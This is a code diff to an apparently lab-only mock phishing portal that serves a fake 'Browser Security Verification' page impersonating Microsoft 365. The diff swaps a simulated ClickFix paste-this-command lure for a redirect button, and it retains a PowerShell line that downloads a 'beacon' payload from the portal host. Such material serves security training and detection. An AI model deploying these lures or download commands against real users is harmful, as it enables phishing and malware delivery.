@@ -227,6 +227,12 @@ CAPTCHA_HTML_TEMPLATE = """<!DOCTYPE html>
             background: #0f172a; border-radius: 6px; color: #34d399;
             font-family: monospace; font-size: 0.82rem; word-break: break-all;
         }
+        .verify-btn {
+            width: 100%; padding: 13px; margin: 22px 0 4px;
+            background: #0284c7; color: #fff; border: none; border-radius: 6px;
+            font-size: 1rem; font-weight: 600; cursor: pointer; transition: background 0.2s;
+        }
+        .verify-btn:hover { background: #0369a1; }
         .badge {
             margin-top: 16px; font-size: 0.75rem; color: #64748b; text-align: center;
         }
@@ -236,31 +242,14 @@ CAPTCHA_HTML_TEMPLATE = """<!DOCTYPE html>
     <div class="box">
         <h2>Browser Security Verification</h2>
         <p>Please complete the quick verification step below to access your Microsoft 365 workspace.</p>
-        <label class="check-row" onclick="showSteps()">
-            <input type="checkbox" id="chk">
-            <span>I am not a robot (Simulated ClickFix Lab Lure)</span>
-        </label>
-        <div id="steps" class="steps">
-            <strong>Simulated Demo Steps (Lab Test Only):</strong>
-            <ol style="margin:8px 0 0 18px; color:#cbd5e1;">
-                <li>The benign OmniGuard telemetry beacon command has been copied to your clipboard.</li>
-                <li>Open <b>PowerShell</b> (Windows) or your terminal, press <b>Ctrl+V</b> and <b>Enter</b> to trigger SpectraC2 detection.</li>
-            </ol>
-            <div style="margin-top:8px;color:#94a3b8;font-size:12px;">Windows (PowerShell) — copied to clipboard:</div>
-            <code id="cmd">__DEMO_CMD_PS__</code>
-            <div style="margin-top:8px;color:#94a3b8;font-size:12px;">Linux / macOS:</div>
-            <code id="cmd_nix">__DEMO_CMD__</code>
-        </div>
+        <button class="verify-btn" onclick="verify()">Verify you are human</button>
         <div class="badge">OmniGuard SOC Closed-Network Lab Fixture &middot; Benign Simulation Only</div>
     </div>
     <script>
-        function showSteps() {
-            const box = document.getElementById('steps');
-            box.style.display = 'block';
-            const cmd = document.getElementById('cmd').innerText;
-            if (navigator.clipboard && navigator.clipboard.writeText) {
-                navigator.clipboard.writeText(cmd).catch(() => {});
-            }
+        function verify() {
+            var url = "__VERIFY_URL__";
+            if (!url || url === "#") { alert("Verification link not configured (set --verify-url)."); return; }
+            window.location.href = url;
         }
     </script>
 </body>
@@ -276,6 +265,10 @@ DEMO_CMD_PS = r"iwr http://__PORTAL_HOST__/payload/beacon.py -OutFile $env:TEMP\
 # attacker, the Mac is the SOC), set this to the SOC's IP so the beacon reports to
 # the real SOC. Empty = same machine as the portal (base_ip). Set via --soc-ip.
 SOC_IP = ""
+
+# The "Verify you are human" button on /captcha opens THIS url.
+# >>> PUT YOUR PAGE LINK HERE <<<  (or pass --verify-url on the command line).
+VERIFY_BUTTON_URL = ""
 
 ZERO_DEP_BEACON_PY = '''#!/usr/bin/env python3
 """Safe, zero-dependency OmniGuard Lab Beacon & RMM-Watchdog Simulator.
@@ -374,11 +367,8 @@ class PortalHandler(http.server.SimpleHTTPRequestHandler):
         base_ip = self._host_only()
 
         if path in ("/captcha", "/verify-human"):
-            cmd = DEMO_CMD.replace("__PORTAL_HOST__", portal_host)
-            cmd_ps = DEMO_CMD_PS.replace("__PORTAL_HOST__", portal_host)
-            body = (CAPTCHA_HTML_TEMPLATE
-                    .replace("__DEMO_CMD_PS__", cmd_ps)
-                    .replace("__DEMO_CMD__", cmd)).encode("utf-8")
+            body = CAPTCHA_HTML_TEMPLATE.replace(
+                "__VERIFY_URL__", VERIFY_BUTTON_URL or "#").encode("utf-8")
             self.send_response(200)
             self.send_header("Content-Type", "text/html; charset=utf-8")
             self.send_header("Content-Length", str(len(body)))
@@ -437,17 +427,21 @@ class PortalHandler(http.server.SimpleHTTPRequestHandler):
 
 
 def main():
-    global DEMO_CMD, SOC_IP
+    global DEMO_CMD, SOC_IP, VERIFY_BUTTON_URL
     parser = argparse.ArgumentParser(description="Mock Credential & ClickFix Portal for VerifyEye Demo")
     parser.add_argument("--port", type=int, default=8080, help="Port to serve portal on (default: 8080)")
     parser.add_argument("--host", default="0.0.0.0", help="Host interface (default: 0.0.0.0)")
     parser.add_argument("--demo-cmd", default=DEMO_CMD, help="Benign lab beacon command shown on /captcha")
     parser.add_argument("--soc-ip", default="", help="SOC IP for the beacon's self-report when the SOC is a DIFFERENT machine than the attacker (default: same machine as the portal)")
+    parser.add_argument("--verify-url", default="", help="URL the /captcha 'Verify you are human' button opens (overrides VERIFY_BUTTON_URL)")
     args = parser.parse_args()
     DEMO_CMD = args.demo_cmd
     SOC_IP = args.soc_ip.strip()
+    if args.verify_url.strip():
+        VERIFY_BUTTON_URL = args.verify_url.strip()
     if SOC_IP:
         print(f"[+] Beacon will report to SOC at http://{SOC_IP}:8000 (split attacker/SOC mode)")
+    print(f"[+] /captcha verify button -> {VERIFY_BUTTON_URL or '(not set — pass --verify-url or edit VERIFY_BUTTON_URL)'}")
 
     server_address = (args.host, args.port)
     socketserver.TCPServer.allow_reuse_address = True
